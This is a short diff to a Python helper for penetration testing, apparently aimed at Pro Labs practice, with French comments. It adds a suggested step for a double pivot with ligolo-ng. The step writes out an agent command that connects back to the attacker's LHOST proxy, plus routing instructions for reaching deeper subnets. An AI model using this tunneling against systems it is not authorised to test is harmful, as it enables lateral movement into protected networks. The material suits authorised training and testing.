@@ -817,6 +817,19 @@ def _side_quests(state: State) -> list[dict]:
                     "status": "todo", "severity": f.get("severity", "medium"),
                     "command": command, "ref": f.get("ref", ""), "auto": False})
     out += _extra_quests(state)
+    # Cette machine est elle-même un pivot (atteinte en passant par une autre) : si elle voit un
+    # réseau que le premier pivot ne voit pas, un deuxième agent ligolo-ng (même connexion retour,
+    # même ligolo-proxy déjà ouvert) l'étend sans rien de nouveau côté attaquant (Pro Labs).
+    if state.via:
+        out.append({"id": "side:pivot:double-ligolo", "line": "side", "cat": "pivot", "status": "todo",
+                    "severity": "medium", "title": "Pivoter encore plus loin (double pivot ligolo-ng)",
+                    "why": f"Cette machine est elle-même atteinte en passant par « {state.via} ». Si elle voit "
+                           "un réseau que ce premier pivot ne voit pas, lance ICI ce même agent : il rejoint "
+                           "le ligolo-proxy déjà ouvert comme une deuxième session, sans rien installer de "
+                           "nouveau côté attaquant. Dans sa console : « session » (choisis la nouvelle), puis "
+                           "« ip route add <sous-réseau> dev ligolo ».",
+                    "command": f"agent -connect {state.lhost or 'LHOST'}:11601 -ignore-cert",
+                    "ref": "", "auto": False})
     # Chaque mot de passe trouvé : le rejouer sur les comptes de la machine.
     seen = set()
     for c in state.creds:
